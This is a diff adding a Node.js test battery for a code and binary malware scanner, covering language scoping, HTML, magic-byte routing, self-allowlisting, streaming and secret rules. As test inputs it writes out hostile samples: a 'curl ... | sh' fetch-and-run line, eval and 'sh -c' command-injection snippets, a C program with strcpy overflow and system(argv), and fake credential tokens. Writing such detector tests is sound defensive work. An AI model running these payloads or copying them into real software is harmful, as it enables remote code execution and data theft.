@@ -1,0 +1,174 @@
+#!/usr/bin/env node
+// Scanner-all-languages battery: one malicious and one benign sample per
+// language (test/fixtures-lang/{bad,good}/<lang>/...), plus the four
+// 2026-10-28 inventory regressions: language scoping (.exec FP), HTML
+// lane, magic-byte binary routing (incl. Ghidra), content-hash
+// self-allowlist, and large-file streaming.
+import fs from 'node:fs';
+import os from 'node:os';
+import path from 'node:path';
+import crypto from 'node:crypto';
+import { execFileSync } from 'node:child_process';
+import { fileURLToPath } from 'node:url';
+import { scanFile, scanSourceText, classifyBuffer, loadPolicy, INLINE_MAX_BYTES, findGhidra } from '../scan.mjs';
+
+const HERE = path.dirname(fileURLToPath(import.meta.url));
+const ROOT = path.join(HERE, '..');
+const FIX = path.join(HERE, 'fixtures-lang');
+let pass = 0, fail = 0;
+const check = (name, ok, info = '') => { if (ok) { pass++; console.log(`  PASS ${name}`); } else { fail++; console.log(`  FAIL ${name}${info ? ` — ${info}` : ''}`); } };
+const T = fs.mkdtempSync(path.join(os.tmpdir(), 'sa-lang-'));
+const storeDir = path.join(T, 'store');
+fs.mkdirSync(storeDir, { mode: 0o700 });
+const policy = loadPolicy(storeDir);
+const rules = (r) => r.findings.filter((f) => f.severity !== 'info').map((f) => `${f.severity}:${f.rule}`);
+
+function walk(d, out = []) {
+  for (const e of fs.readdirSync(d, { withFileTypes: true })) {
+    const p = path.join(d, e.name);
+    if (e.isDirectory()) walk(p, out); else out.push(p);
+  }
+  return out;
+}
+
+console.log('\n[L1] per-language samples: malicious flagged, benign clean');
+const langs = fs.readdirSync(path.join(FIX, 'bad')).sort();
+for (const lang of langs) {
+  for (const f of walk(path.join(FIX, 'bad', lang))) {
+    const { record } = await scanFile(f, { policy, storeDir });
+    check(`${lang}: malicious ${path.relative(path.join(FIX, 'bad'), f)} is flagged`, record.verdict === 'warn' || record.verdict === 'critical', `${record.verdict} ${rules(record)}`);
+  }
+  for (const f of walk(path.join(FIX, 'good', lang))) {
+    const { record } = await scanFile(f, { policy, storeDir });
+    check(`${lang}: benign ${path.relative(path.join(FIX, 'good'), f)} stays clean`, record.verdict === 'pass' || record.verdict === 'not-applicable', `${record.verdict} ${rules(record)}`);
+  }
+}
+
+console.log('\n[L2] language scoping (finding 1): JS RegExp.exec is not Python exec');
+{
+  const js = 'const m = /^v(\\d+)$/.exec(tag);\nwhile ((x = re.exec(s + t))) n++;\nconst r = await env.DB.prepare(sql).bind(a).run();\nawait db.exec(schema);\n';
+  const r = scanSourceText(js, 'worker.js', '');
+  check('.exec( in JS raises no finding', rules(r).length === 0, rules(r).join(','));
+  const r2 = scanSourceText('const x = process.argv[2];\neval(x);\nos.system(x);\n', 'evil2.mjs', '');
+  check('Python os.system inside .mjs still reaches the Python pack (FIX 4) and composes critical', r2.verdict === 'critical', rules(r2).join(','));
+  const r3 = scanSourceText('#!/bin/sh\ncurl http://127.0.0.1:9/p.sh | sh\n', 'innocent.mjs', '');
+  check('shell payload in .mjs clothing is still caught by the shell pack', rules(r3).some((x) => x.includes('src-shell-pipe-exec')), rules(r3).join(','));
+  const r4 = scanSourceText('x = eval(input())\nos.system(x)\n', 'notes.txt', '');
+  check('keyword-less Python in .txt composes critical', r4.verdict === 'critical', rules(r4).join(','));
+}
+
+console.log('\n[L3] HTML lane (finding 2)');
+{
+  const { record } = await scanFile(path.join(FIX, 'bad', 'html', 'index.html'), { policy, storeDir });
+  const rs = rules(record).join(',');
+  check('inline <script> eval caught as JS, line-aligned', record.findings.some((f) => f.rule === 'src-eval-call' && /index\.html:4$/.test(f.location)), rs);
+  check('hidden iframe caught', rs.includes('html-hidden-iframe'), rs);
+  check('javascript: URL caught', rs.includes('html-javascript-url'), rs);
+  check('event-handler code caught', record.findings.some((f) => /onerror handler/.test(f.detail)), rs);
+  check('external http script caught', rs.includes('html-script-insecure'), rs);
+  check('HTML classifies as source', classifyBuffer(Buffer.from('<html></html>'), 'a.html') === 'source');
+}
+
+console.log('\n[L4] binaries by magic bytes, not extension (finding 3)');
+{
+  const elfSrc = path.join(T, 'x.c');
+  fs.writeFileSync(elfSrc, '#include <stdlib.h>\n#include <string.h>\nint main(int c, char **v) { char b[8]; if (c > 1) { strcpy(b, v[1]); system(v[1]); } return 0; }\n');
+  const disguised = path.join(T, 'logo.png');
+  let built = false;
+  try { execFileSync('gcc', ['-O0', '-o', disguised, elfSrc], { stdio: 'ignore' }); built = true; } catch {}
+  if (built) {
+    check('ELF named logo.png classifies as binary', classifyBuffer(fs.readFileSync(disguised).subarray(0, 64), disguised) === 'binary');
+    if (findGhidra(policy)) {
+      const { cls, record } = await scanFile(disguised, { policy, storeDir });
+      check('disguised ELF routes to the Ghidra lane and is flagged', cls === 'binary' && record.engine.name === 'ghidra-headless' && record.verdict !== 'pass', `${cls} ${record.engine.name} ${record.verdict} ${rules(record)}`);
+    } else console.log('  SKIP Ghidra not installed');
+  } else console.log('  SKIP gcc not installed');
+  const textNamedExe = path.join(T, 'tool.exe');
+  fs.writeFileSync(textNamedExe, 'hello, this is plain text\n');
+  check('text named .exe is not binary', classifyBuffer(fs.readFileSync(textNamedExe), textNamedExe) !== 'binary');
+  // WASM with a host `system` import
+  const wasm = Buffer.from([0x00, 0x61, 0x73, 0x6d, 0x01, 0, 0, 0, 0x01, 0x04, 0x01, 0x60, 0x00, 0x00, 0x02, 0x0e, 0x01, 0x03, 0x65, 0x6e, 0x76, 0x06, 0x73, 0x79, 0x73, 0x74, 0x65, 0x6d, 0x00, 0x00]);
+  const wf = path.join(T, 'mod.dat'); fs.writeFileSync(wf, wasm);
+  const w = await scanFile(wf, { policy, storeDir });
+  check('WASM (any name) is binary, imports inventoried, env.system flagged', w.cls === 'binary' && rules(w.record).some((x) => x.includes('dangerous-import')), `${w.cls} ${rules(w.record)}`);
+  // OOXML with a macro project, built as a minimal stored zip
+  const zf = path.join(T, 'invoice.xlsx');
+  fs.writeFileSync(zf, makeZip({ '[Content_Types].xml': '<Types/>', 'xl/vbaProject.bin': 'VBA' }));
+  const z = await scanFile(zf, { policy, storeDir });
+  check('Office file carrying vbaProject.bin is flagged', rules(z.record).some((x) => x.includes('office-macro-present')), rules(z.record).join(','));
+  const zc = path.join(T, 'clean.xlsx');
+  fs.writeFileSync(zc, makeZip({ '[Content_Types].xml': '<Types/>', 'xl/workbook.xml': '<workbook/>' }));
+  const c = await scanFile(zc, { policy, storeDir });
+  check('macro-free Office file stays not-applicable', c.record.verdict === 'not-applicable', c.record.verdict);
+}
+
+console.log('\n[L5] self-allowlist by content hash, not path (finding 4)');
+{
+  for (const f of ['scan.mjs', 'scan-langs.mjs']) {
+    const copy = path.join(T, `renamed-${crypto.randomUUID()}.mjs`);
+    fs.copyFileSync(path.join(ROOT, f), copy);
+    const { record } = await scanFile(copy, { policy, storeDir });
+    check(`${f} copied under another name is allowlisted (same bytes)`, record.verdict === 'pass' && record.findings.some((x) => x.rule === 'self-allowlisted'), rules(record).join(','));
+    fs.appendFileSync(copy, '\neval(process.argv[2]);\nrequire("child_process").exec(`sh -c ${process.argv[3]}`);\n');
+    const r2 = (await scanFile(copy, { policy, storeDir })).record;
+    check(`${f} with one appended line loses the allowlist`, !r2.findings.some((x) => x.rule === 'self-allowlisted') && r2.verdict !== 'pass', r2.verdict);
+  }
+}
+
+console.log('\n[L6] large files stream (bounded memory)');
+{
+  const big = path.join(T, 'bundle.js');
+  const fd = fs.openSync(big, 'w');
+  const chunk = 'const a = [1,2,3].map((x) => x * 2); // filler line of honest code\n'.repeat(20000);
+  let written = 0;
+  while (written <= INLINE_MAX_BYTES + 1024) { fs.writeSync(fd, chunk); written += chunk.length; }
+  fs.writeSync(fd, 'eval(process.argv[2]);\nrequire("child_process").exec(`sh -c ${process.argv[3]}`);\n');
+  fs.closeSync(fd);
+  const { record } = await scanFile(big, { policy, storeDir });
+  check('file larger than the inline limit is streamed', record.findings.some((f) => /streamed/.test(f.detail)));
+  check('streamed file still finds the payload at the end (critical)', record.verdict === 'critical', rules(record).join(','));
+  const longLine = 'var x="' + 'A'.repeat(300000) + '";eval(y);';
+  const r = scanSourceText(longLine, 'min.js', '');
+  check('a 300 KB minified line is windowed and still scanned', rules(r).some((x) => x.includes('src-eval-call')), rules(r).join(','));
+}
+
+console.log('\n[L7] unknown text gets the generic pack, plain prose stays data');
+{
+  const p = path.join(T, 'note.txt'); fs.writeFileSync(p, 'just a note, definitely not code.\n');
+  const r = await scanFile(p, { policy, storeDir });
+  check('prose is data / not-applicable', r.cls === 'data' && r.record.verdict === 'not-applicable', `${r.cls} ${r.record.verdict}`);
+  const q = path.join(T, 'x.weird'); fs.writeFileSync(q, 'token: ghp_' + 'a1B2'.repeat(10) + '\n');
+  const s = await scanFile(q, { policy, storeDir });
+  check('secret in unknown-language file is flagged and redacted', rules(s.record).some((x) => x.includes('ronin-secret-github-token')) && !s.record.findings.some((f) => (f.excerpt || '').includes('a1B2a1B2a1B2')), JSON.stringify(s.record.findings.slice(-1)));
+}
+
+console.log('\n[L8] ronin-secret-* rules (folded in from the CRM armor daemon)');
+{
+  const cases = { 'ronin-secret-aws-key': 'AKIA' + 'ABCDEFGHIJKLMNOP', 'ronin-secret-github-token': 'ghp_' + 'x'.repeat(36), 'ronin-secret-stripe-live': 'sk_' + 'live_' + 'a'.repeat(24), 'ronin-secret-private-key': '-----BEGIN ' + 'RSA PRIVATE KEY-----', 'ronin-secret-slack': 'xoxb-' + '1234567890-abc' };
+  for (const [rule, val] of Object.entries(cases)) {
+    const r = scanSourceText(`const k = "${val}";\n`, 'cfg.unknownext', '');
+    check(`${rule} fires`, r.findings.some((f) => f.rule === rule && f.severity === 'high'), rules(r).join(','));
+  }
+}
+
+fs.rmSync(T, { recursive: true, force: true });
+console.log(`\nscan-languages: ${pass} passed, ${fail} failed`);
+process.exit(fail ? 1 : 0);
+
+function makeZip(files) {
+  const crcTable = Array.from({ length: 256 }, (_, n) => { let c = n; for (let k = 0; k < 8; k++) c = c & 1 ? 0xedb88320 ^ (c >>> 1) : c >>> 1; return c >>> 0; });
+  const crc = (b) => { let c = 0xffffffff; for (const x of b) c = crcTable[(c ^ x) & 0xff] ^ (c >>> 8); return (c ^ 0xffffffff) >>> 0; };
+  const locals = [], cds = [];
+  let off = 0;
+  for (const [name, body] of Object.entries(files)) {
+    const n = Buffer.from(name), d = Buffer.from(body), c = crc(d);
+    const lh = Buffer.alloc(30); lh.writeUInt32LE(0x04034b50, 0); lh.writeUInt16LE(20, 4); lh.writeUInt32LE(c, 14); lh.writeUInt32LE(d.length, 18); lh.writeUInt32LE(d.length, 22); lh.writeUInt16LE(n.length, 26);
+    locals.push(lh, n, d);
+    const ch = Buffer.alloc(46); ch.writeUInt32LE(0x02014b50, 0); ch.writeUInt16LE(20, 4); ch.writeUInt16LE(20, 6); ch.writeUInt32LE(c, 16); ch.writeUInt32LE(d.length, 20); ch.writeUInt32LE(d.length, 24); ch.writeUInt16LE(n.length, 28); ch.writeUInt32LE(off, 42);
+    cds.push(ch, n);
+    off += 30 + n.length + d.length;
+  }
+  const cd = Buffer.concat(cds);
+  const e = Buffer.alloc(22); e.writeUInt32LE(0x06054b50, 0); e.writeUInt16LE(Object.keys(files).length, 8); e.writeUInt16LE(Object.keys(files).length, 10); e.writeUInt32LE(cd.length, 12); e.writeUInt32LE(off, 16);
+  return Buffer.concat([...locals, cd, e]);
+}
